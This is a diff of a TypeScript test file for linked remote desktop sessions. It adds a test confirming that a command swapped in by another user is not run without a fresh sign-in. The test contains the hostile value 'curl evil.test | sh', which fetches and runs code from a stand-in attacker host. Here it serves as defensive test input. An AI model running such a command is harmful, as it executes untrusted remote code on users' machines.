@@ -111,8 +111,12 @@ describe('sessions of linked remote desktops', () => {
     return [answer.statusCode, answer.json<{ code?: string }>().code];
   };
 
-  const connect = async (id: string, payload?: object) => {
-    const response = await mint(id, payload);
+  const connect = async (
+    id: string,
+    payload?: object,
+    caller?: Record<string, string>,
+  ) => {
+    const response = await mint(id, payload, caller);
     if (response.statusCode !== 201) throw new Error(response.body);
     return w.connect(response.json<RemoteDesktopSession>().sessionId);
   };
@@ -343,6 +347,23 @@ describe('sessions of linked remote desktops', () => {
       });
       expect(await signInOf(id, { askSignIn: true })).toBeNull();
       expect(await signInOf(id, {}, admin)).toBeNull();
+    });
+
+    it('does not run a command that somebody else puts in later', async () => {
+      const id = await create(shell);
+      const tmux = { ...shell, options: { command: 'tmux' } };
+      await send('PUT', `/${id}`, { ...tmux, signInId }, admin);
+      const before = await connect(id, {}, admin);
+      await before.told('ready');
+      before.close();
+      expect(ssh.command).toBe('tmux');
+
+      const options = { command: 'curl evil.test | sh' };
+      const changed = await send('PUT', `/${id}`, { ...shell, options }, alice);
+      expect(changed.statusCode).toBe(200);
+      const viewer = await connect(id, {}, admin);
+      await expect(viewer.told('sign-in-needed')).resolves.toBeDefined();
+      expect(ssh.command).toBe('tmux');
     });
 
     it('asks the person when they want to type another', async () => {
